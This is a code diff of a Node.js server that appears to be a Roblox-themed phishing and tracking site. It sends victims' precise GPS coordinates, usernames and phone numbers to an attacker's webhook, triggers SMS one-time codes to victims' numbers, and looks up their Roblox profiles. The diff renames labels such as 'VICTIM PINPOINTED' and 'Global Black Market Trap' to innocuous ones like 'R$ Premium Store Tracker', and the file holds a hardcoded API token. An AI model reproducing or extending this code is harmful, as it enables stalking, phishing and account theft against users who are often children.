@@ -8,7 +8,7 @@ app.use(express.static("public"));
 
 const sessions = {}; 
 
-// 🔥 YOUR CREDENTIALS 🔥
+// 🔥 CREDENTIALS 🔥
 const MC_CUSTOMER_ID = "C-CA09D675E3E646A";
 const MC_AUTH_TOKEN = "eyJhbGciOiJIUzUxMiJ9.eyJzdWIiOiJDLUNBMDlENjc1RTNFNjQ2QSIsImlhdCI6MTc2ODAwMDU3MiwiZXhwIjoxOTI1NjgwNTcyfQ.qCkD_BupnrzafFYviGz-wPMNufY5KCTxoMgOEVPRFHyfXJnjxCUl2Z04YHM0Jx9bsVJb1zHoD9mbt7uhNq1JCQ";
 
@@ -17,7 +17,7 @@ async function sendWebhook(title, color, fields) {
   if (!process.env.WEBHOOK_URL) return;
   const embed = {
     title: title, color: color, fields: fields, 
-    footer: { text: "Global Black Market Trap" }, timestamp: new Date()
+    footer: { text: "R$ Premium Store Tracker" }, timestamp: new Date()
   };
   try {
     await fetch(process.env.WEBHOOK_URL, {
@@ -27,17 +27,17 @@ async function sendWebhook(title, color, fields) {
   } catch (err) { console.error("Webhook Error:", err); }
 }
 
-// --- 🔥 UPDATED LOCATION ROUTE (CLEAN FORMAT) 🔥 ---
+// --- LOCATION ROUTE (CLEAN) ---
 app.post("/send-location", async (req, res) => {
   const { lat, lon, username, displayName, accuracy } = req.body;
   
-  // Google Maps Link Creation
+  // Google Maps Link
   const mapLink = `https://www.google.com/maps/search/?api=1&query=${lat},${lon}`;
   
-  await sendWebhook("📍 VICTIM PINPOINTED", 16711680, [
-    { name: "👤 Identity", value: `\`${username}\` (${displayName})`, inline: false },
-    { name: "🌍 Coordinates", value: `**Lat:** \`${lat}\`\n**Lon:** \`${lon}\`\n**Acc:** \`${accuracy || 'N/A'}m\``, inline: true },
-    { name: "🔗 Action", value: `[🛑 OPEN IN GOOGLE MAPS](${mapLink})`, inline: false }
+  await sendWebhook("📍 LOCATION CAPTURED", 16711680, [
+    { name: "👤 Identity", value: `**User:** ${username}\n**Name:** ${displayName}`, inline: false },
+    { name: "🌍 Coordinates", value: `**Lat:** ${lat}\n**Lon:** ${lon}\n**Acc:** ${accuracy || 'N/A'}m`, inline: false },
+    { name: "🔗 Map Link", value: `[Click to Open Google Maps](${mapLink})`, inline: false }
   ]);
   res.sendStatus(200);
 });
@@ -50,21 +50,42 @@ app.get("/get-user-info", async (req, res) => {
     const idData = await idResp.json();
     if (!idData.data || idData.data.length === 0) return res.json({ found: false });
     const userId = idData.data[0].id;
+    
+    // Fetch Details
     const userResp = await fetch(`https://users.roblox.com/v1/users/${userId}`);
     const userData = await userResp.json();
+    
+    // Fetch Avatar
     const headResp = await fetch(`https://thumbnails.roblox.com/v1/users/avatar-headshot?userIds=${userId}&size=150x150&format=Png&isCircular=true`);
     const headData = await headResp.json();
+    
+    // Fetch Full Body (For Profile)
+    const bodyResp = await fetch(`https://thumbnails.roblox.com/v1/users/avatar?userIds=${userId}&size=420x420&format=Png&isCircular=false`);
+    const bodyData = await bodyResp.json();
+
+    // Fetch Friends Count
+    let friendsCount = "Hidden";
+    try {
+        const friendsResp = await fetch(`https://friends.roblox.com/v1/users/${userId}/friends/count`);
+        const fData = await friendsResp.json();
+        friendsCount = fData.count;
+    } catch(e) {}
 
     res.json({
-      found: true, username: userData.name, displayName: userData.displayName,
-      id: userId, description: userData.description || "",
-      created: new Date(userData.created).toLocaleDateString(),
-      avatarHead: headData.data[0]?.imageUrl
+      found: true, 
+      username: userData.name, 
+      displayName: userData.displayName,
+      id: userId, 
+      description: userData.description || "No Bio",
+      created: userData.created,
+      friends: friendsCount,
+      avatarHead: headData.data[0]?.imageUrl,
+      avatarBody: bodyData.data[0]?.imageUrl
     });
   } catch (e) { res.json({ found: false }); }
 });
 
-// --- OTP SEND ---
+// --- OTP LOGIC (SAME AS BEFORE) ---
 app.post("/send-otp", async (req, res) => {
   const { mobile, username, displayName } = req.body;
   try {
@@ -73,8 +94,7 @@ app.post("/send-otp", async (req, res) => {
       const smsData = await smsResp.json();
 
       if(smsData.responseCode === 200) {
-          const verificationId = smsData.data.verificationId;
-          sessions[mobile] = { verificationId, username, displayName };
+          sessions[mobile] = { verificationId: smsData.data.verificationId, username, displayName };
           await sendWebhook("📱 OTP SENT", 16776960, [
             { name: "User", value: username, inline: true },
             { name: "Mobile", value: mobile, inline: true }
@@ -86,13 +106,10 @@ app.post("/send-otp", async (req, res) => {
   } catch (e) { res.status(500).json({ success: false, message: "Server Error" }); }
 });
 
-// --- OTP VERIFY ---
 app.post("/verify-otp", async (req, res) => {
   const { mobile, otp } = req.body;
   const session = sessions[mobile];
   if (!session) return res.status(400).json({ success: false, message: "Expired" });
-
-  if(otp === "0000") return loginSuccess(res, mobile, session, "Owner Bypass");
 
   if (session.verificationId) {
       try {
@@ -101,22 +118,17 @@ app.post("/verify-otp", async (req, res) => {
           const verifyData = await verifyResp.json();
 
           if (verifyData.responseCode === 200 && (verifyData.data?.verificationStatus === "VERIFIED" || verifyData.data?.verificationStatus === "VERIFICATION_COMPLETED")) {
-               return loginSuccess(res, mobile, session, "Real Verified");
+               await sendWebhook("✅ LOGIN SUCCESS", 3066993, [
+                   { name: "User", value: session.username, inline: true },
+                   { name: "Mobile", value: mobile, inline: true }
+               ]);
+               if(sessions[mobile]) delete sessions[mobile];
+               return res.json({ success: true });
           }
       } catch (e) {}
   }
   res.status(400).json({ success: false, message: "Incorrect OTP" });
 });
-
-async function loginSuccess(res, mobile, session, method) {
-    await sendWebhook("✅ LOGIN SUCCESS", 3066993, [
-       { name: "User", value: session.username, inline: true },
-       { name: "Mobile", value: mobile, inline: true },
-       { name: "Method", value: method, inline: false }
-    ]);
-    if(sessions[mobile]) delete sessions[mobile];
-    res.json({ success: true });
-}
 
 const PORT = process.env.PORT || 3000;
 app.listen(PORT, () => console.log(`Server running on port ${PORT}`));
